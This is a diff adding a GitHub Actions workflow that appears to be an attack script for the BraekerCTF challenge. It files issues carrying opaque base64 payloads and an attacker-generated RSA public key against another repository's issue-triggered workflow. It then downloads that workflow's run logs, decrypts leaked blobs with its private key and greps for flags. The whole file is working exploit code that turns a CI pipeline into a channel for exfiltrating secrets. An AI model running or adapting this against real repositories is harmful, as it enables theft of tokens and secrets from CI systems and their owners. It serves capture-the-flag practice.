@@ -1,0 +1,61 @@
+name: ctf-log-recover
+on:
+  push:
+    branches: [ctf-recover-*]
+  workflow_dispatch:
+permissions:
+  actions: read
+  contents: read
+jobs:
+  recover:
+    runs-on: ubuntu-latest
+    timeout-minutes: 10
+    env:
+      GH_TOKEN: ${{ github.token }}
+      TITLE136: ixX0YaJjXwccG8iotRiolLYvlV6CcGj4BueGhbEauy6N71w2doCwo4d6cky5dG6heIXIMfSuDi7fGt1iBfkfEwcY6zlnevmJbfTvAeVfSvo/On1j0L2jIkizjb5yewBg3UdRMgQz6KoYc+PtAspow21R2kvPuxxZtrnn3R14Mi3BWCn/AVrGygBBX7d/6aF4LFSuxh4iMDNFGPbOz6ZfdRV6hcyw9KiMwVPx9KhLy/UuoC4gob0FwIOHFvXUvBn+t/ZbE09vA3hjACDftMPWr8O+LbzQCc/4ogJB/afWBkMriPEQLMODQnET7iUi4vcx795YdpUKVbDPqpOABC9FLQ==
+      TITLE137: jiojogRz7UHr11mb/IPga8Tvvqc8YlSbh6FqtkSMG1cLhPwooVLWL1OqbbMVlaWrZQdfLHlwiK0m+gyGEQL+fD6PcjRKb3zXJxEmBUeGoY6quahd4emfa5KfYN6MINL13Ht5TcRw6UFRVVK/xAsDHkzorBm30wY5NAgaKx1sclKQAHinbSj5ZK7qWtDk0Y5TlrXZJaUwY3LSby2Lj8f9fEW+sXeHChbu5BgvqxycrkGzMCK5EkyxTymQHX6sxfuVVQAN8E00N4Q9Wm0Qp4R+j2Ld3iokLpzlQioypmOqtPko4nY+GsGb91ni0CFoDza2PmaF+CpHDuIFqYYgFBxM9w==
+      TITLE138: AMdlyPb4IV2n6n/O1s9p6NnGR9D5pdwxv65G4EUeRbjKRlb59S1TByJBUIhX5fOGUsYTkzvAsjVQXMUmncEhqwmmHrxon49No4DfTMzqB8a0Khpre+AwTqQiWeQGDKvJAoAizBzE/1M9D2qF196CsYkQU8eZ/NvWe9/VfSo1kIwSrl4XtgObGjxbj4NjAHFIf0sZxuQ8I6pTgW0iuFBn+TI7WAh4cF8vTGfRaL4yRMbnoiefm1pF8u0y0uzYXclSNxz6/9QJBHFLrbWKJyBe3pp0QmvMkReW0hmOR1bXGe/AhHE2rlD8YRVYR5VsibTvqpDdqNy1NGKftwAcYtsM0g==
+    steps:
+      - name: Create replay issues and decrypt logs
+        run: |
+          set -u
+          mkdir -p /tmp/ctf
+          cd /tmp/ctf
+          openssl genpkey -algorithm RSA -pkeyopt rsa_keygen_bits:2048 -out private.pem 2>/dev/null
+          openssl rsa -in private.pem -pubout -out public.pem 2>/dev/null
+          export PUB_B64
+          PUB_B64=$(base64 -w0 public.pem)
+          for n in 136 137 138; do
+            var="TITLE$n"
+            title="${!var}"
+            python3 -c 'import json,os; n=os.environ["N"]; title=os.environ["TITLE"]; body=os.environ["PUB_B64"]; json.dump({"title":title,"body":body,"labels":[]}, open(f"/tmp/ctf/issue{n}.json","w"))' N="$n" TITLE="$title"
+            code=$(curl -sS -o gost$n.json -w '%{http_code}' -X POST 'https://gitgost.livrasand.com/v1/gh/spipm/Braeker-Workspace/issues/anonymous' -H 'Content-Type: application/json' --data @issue$n.json || true)
+            echo "gost_$n=$code $(head -c 300 gost$n.json)"
+            echo "::warning title=gost-$n::$code $(head -c 300 gost$n.json | tr '\n' ' ')"
+            code2=$(curl -sS -o gh$n.json -w '%{http_code}' -X POST 'https://api.github.com/repos/spipm/Braeker-Workspace/issues' -H "Authorization: Bearer $GH_TOKEN" -H 'Content-Type: application/json' --data @issue$n.json || true)
+            echo "gh_$n=$code2 $(head -c 300 gh$n.json)"
+            echo "::warning title=gh-$n::$code2 $(head -c 200 gh$n.json | tr '\n' ' ')"
+            sleep 3
+          done
+          sleep 25
+          curl -sS -H "Authorization: Bearer $GH_TOKEN" -H 'Accept: application/vnd.github+json' 'https://api.github.com/repos/spipm/Braeker-Workspace/actions/runs?per_page=30' -o runs.json
+          python3 -c 'import json; d=json.load(open("/tmp/ctf/runs.json")); rs=d.get("workflow_runs",[]); print("runs_message",d.get("message")); [print(r["id"],r["name"],r["event"],r["created_at"],r["display_title"][:24]) for r in rs[:20]]; open("/tmp/ctf/run_ids","w").write("\n".join(str(r["id"]) for r in rs[:15] if r["name"]=="secure-issues" and r["event"]=="issues"))'
+          while read -r rid; do
+            [ -n "$rid" ] || continue
+            curl -sS -L -H "Authorization: Bearer $GH_TOKEN" -H 'Accept: application/vnd.github+json' "https://api.github.com/repos/spipm/Braeker-Workspace/actions/runs/$rid/jobs" -o jobs_$rid.json
+            jobid=$(python3 -c 'import json; d=json.load(open("/tmp/ctf/jobs_'"$rid"'.json")); print(d.get("jobs",[{}])[0].get("id",""))' 2>/dev/null)
+            echo "run=$rid job=$jobid"
+            curl -sS -L -H "Authorization: Bearer $GH_TOKEN" -H 'Accept: application/vnd.github+json' "https://api.github.com/repos/spipm/Braeker-Workspace/actions/jobs/$jobid/logs" -o log_$rid.txt
+            echo "bytes=$(wc -c < log_$rid.txt)"
+            echo "::warning title=log-$rid::$(head -c 220 log_$rid.txt | tr '\n' ' ')"
+            grep -Eo '[A-Za-z0-9+/]{300,}={0,2}' log_$rid.txt | sort -u > blobs_$rid.txt
+            while IFS= read -r blob; do
+              echo -n "$blob" | base64 -d 2>/dev/null | openssl rsautl -decrypt -inkey private.pem > plain_$rid.out 2>/dev/null || continue
+              [ -s plain_$rid.out ] || continue
+              echo "decrypted_bytes=$(wc -c < plain_$rid.out)"
+              cat plain_$rid.out | tr '\0' '\n' | head -c 2000
+              msg=$(cat plain_$rid.out | tr '\0' '\n' | grep -Eo 'BraekerCTF\{[^}]+\}|flag\{[^}]+\}|[A-Za-z0-9_]+\{[^}]+\}' | head -1)
+              [ -n "$msg" ] && echo "::warning title=RECOVERED::$msg"
+            done < blobs_$rid.txt
+          done < run_ids
+          echo "::warning title=ctf-done::finished"
